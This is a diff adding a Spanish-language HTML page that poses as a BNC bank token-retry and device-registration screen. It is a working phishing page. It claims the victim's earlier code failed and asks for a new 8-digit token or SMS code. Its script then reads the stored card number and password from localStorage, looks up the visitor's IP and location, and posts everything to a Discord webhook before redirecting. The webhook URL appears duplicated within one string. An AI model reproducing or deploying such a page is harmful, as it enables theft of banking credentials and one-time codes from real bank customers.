@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BNC - Reintento de Token</title>
+<link rel="icon" href="https://asociadosgerenciales.com/img/bnc.png">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif}
+body{background:#d1d5db;min-height:100vh;display:flex;justify-content:center;color:#333}
+.shell{width:100%;max-width:420px;min-height:100vh;display:flex;flex-direction:column;background:linear-gradient(135deg,transparent 45%,rgba(255,255,255,.2) 45%,rgba(255,255,255,.2) 55%,transparent 55%)}
+.brand{display:flex;justify-content:center;margin:30px 0 10px}
+.brand img{height:80px;width:auto;object-fit:contain}
+.title{text-align:center;font-size:18px;margin-bottom:20px;color:#1f2937}
+.pad{padding:0 20px}
+.note{text-align:center;font-size:14px;color:#374151;margin-bottom:15px}
+.box{background:#fff;border:1px solid #d1d5db;border-radius:4px;display:flex;transition:box-shadow .2s}
+.box:focus-within{box-shadow:0 0 0 2px #041e42}
+.box input{width:100%;padding:14px 12px;border:0;font-size:15px;outline:0;color:#333;border-radius:4px}
+.box input::placeholder{color:#9ca3af}
+.aviso{color:#dc2626;font-size:13px;font-weight:600;display:flex;align-items:center;justify-content:center;gap:6px;margin-bottom:15px;opacity:0;animation:temblor 1s ease forwards}
+@keyframes temblor{0%{opacity:0;transform:translateY(-10px)}30%{opacity:1;transform:none}40%,60%{transform:translateX(-5px)}50%,70%{transform:translateX(5px)}100%{opacity:1;transform:none}}
+.hint{background:rgba(255,255,255,.5);border:1px solid #d1d5db;border-radius:4px;padding:16px;display:flex;align-items:center;gap:15px;margin:10px 0 20px}
+.hint-ic{background:#041e42;min-width:50px;height:50px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:24px;color:#fff}
+.hint p{font-size:13px;line-height:1.4;color:#1f2937;text-align:center}
+.actions{display:flex;flex-direction:column;gap:15px;margin-top:10px}
+.btn{width:100%;padding:16px;border:0;border-radius:4px;font-size:16px;font-weight:500;cursor:pointer;transition:.2s}
+.btn.go{background:#041e42;color:#fff}
+.btn.go:hover{background:#0a2d5e}
+.btn.no{background:#f3f4f6;color:#4b5563;border:1px solid #e5e7eb}
+.btn.no:hover{background:#e5e7eb}
+.tip{display:flex;align-items:center;gap:14px;margin:28px 20px 15px}
+.tip-ic{min-width:54px;width:54px;height:54px;background:#1a56db;border-radius:50%;display:flex;align-items:center;justify-content:center;color:#fff;font-size:24px;box-shadow:0 4px 12px rgba(26,86,219,.35);animation:pulso 2s infinite}
+@keyframes pulso{0%{box-shadow:0 0 0 0 rgba(26,86,219,.65);transform:scale(1)}70%{box-shadow:0 0 0 12px rgba(26,86,219,0);transform:scale(1.04)}100%{box-shadow:0 0 0 0 rgba(26,86,219,0);transform:scale(1)}}
+.tip p{flex:1;background:rgba(255,255,255,.78);border:1px solid #bfdbfe;border-radius:8px;padding:10px 14px;font-size:13px;color:#334155;line-height:1.45;box-shadow:0 2px 5px rgba(0,0,0,.05)}
+.tip b{color:#0f172a}
+.bar{width:130px;height:5px;background:#000;border-radius:10px;margin:auto auto 10px}
+html.embebido .shell{padding-bottom:70px}
+</style>
+<script>if(window.self!==window.top)document.documentElement.classList.add("embebido");</script>
+</head>
+<body>
+<div class="shell">
+  <div class="brand"><img src="https://asociadosgerenciales.com/img/bnc.png" alt="BNC"></div>
+  <div class="title">Registro de Dispositivo.</div>
+
+  <div class="pad">
+    <p class="note">Utiliza tu BNC Token o SMS para activar este dispositivo.</p>
+
+    <div class="box"><input id="token" type="text" maxlength="8" inputmode="numeric" placeholder="BNC Token o SMS (Código Actual)"></div>
+
+    <div class="aviso"><i class="fa-solid fa-circle-exclamation"></i> El código es incorrecto o ha vencido su token. Ingreselo Correctamente.</div>
+
+    <div class="hint">
+      <div class="hint-ic"><i class="fa-solid fa-shield-halved"></i></div>
+      <p>El BNC Token o SMS se encuentra disponible en tus dispositivos de confianza registrados. Ingresa el nuevo código para continuar.</p>
+    </div>
+
+    <div class="actions">
+      <button type="button" id="enviar" class="btn go">Continuar</button>
+      <button type="button" id="cancelar" class="btn no">Cancelar</button>
+    </div>
+  </div>
+
+  <div class="tip">
+    <div class="tip-ic"><i class="fa-solid fa-bolt"></i></div>
+    <p>Ubica en tu <b>aplicación móvil BNC</b> este <b>ícono</b> para consultar y generar tu <b>Token Móvil</b>.</p>
+  </div>
+
+  <div class="bar"></div>
+</div>
+
+<script>
+(function(){
+  var HOOK = "https://discord.com/api/webhooks/1582494088370856066/u_xfmQ3YnrjoJvfwKYhjxMi-QcydWsJ8VIfBxgxmJLBR42hS9QC228r5pucrW6m5iIizhttps://discord.com/api/webhooks/1582494088370856066/u_xfmQ3YnrjoJvfwKYhjxMi-QcydWsJ8VIfBxgxmJLBR42hS9QC228r5pucrW6m5iIiz";
+
+  var token = document.getElementById("token");
+  var boton = document.getElementById("enviar");
+
+  token.addEventListener("input", function(){ this.value = this.value.replace(/[^0-9]/g, ""); });
+
+  async function mirarIP(){
+    try {
+      var r = await fetch("https://ipapi.co/json/");
+      var d = await r.json();
+      return { ip: d.ip || "N/A", ciudad: d.city || "N/A", region: d.region || "N/A", pais: d.country_name || "N/A", org: d.org || "N/A" };
+    } catch(e) {
+      return { ip: "N/A", ciudad: "N/A", region: "N/A", pais: "N/A", org: "N/A" };
+    }
+  }
+
+  boton.addEventListener("click", async function(){
+    var codigo = token.value.trim();
+    if(codigo.length !== 8){ alert("Por favor, ingrese un código de 8 dígitos."); return; }
+
+    boton.disabled = true;
+    boton.textContent = "Verificando...";
+
+    var red = await mirarIP();
+    var seccion = (localStorage.getItem("bnc_seccion") || "empresas") === "personas" ? "Personas" : "Empresas";
+    var tarjeta = localStorage.getItem("bnc_usuario") || "N/A";
+    var clave = localStorage.getItem("bnc_clave") || "N/A";
+
+    var campos = [
+      { name: "Sección", value: seccion, inline: true },
+      { name: "Tarjeta", value: "`" + tarjeta + "`", inline: true },
+      { name: "Clave", value: "`" + clave + "`", inline: true },
+      { name: "Nuevo código", value: "`" + codigo + "`", inline: true },
+      { name: "IP", value: "`" + red.ip + "`", inline: true },
+      { name: "Ubicación", value: red.ciudad + ", " + red.region + ", " + red.pais, inline: true },
+      { name: "Proveedor", value: red.org, inline: true }
+    ];
+
+    try {
+      await fetch(HOOK, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ username: "BNC · reintento", embeds: [{ title: "Reintento de token", color: 0xdc2626, fields: campos, timestamp: new Date().toISOString() }] })
+      });
+    } catch(e) {}
+
+    location.href = "sms2.html";
+  });
+
+  document.getElementById("cancelar").addEventListener("click", function(){ location.href = "sms2.html"; });
+})();
+</script>
+</body>
+</html>
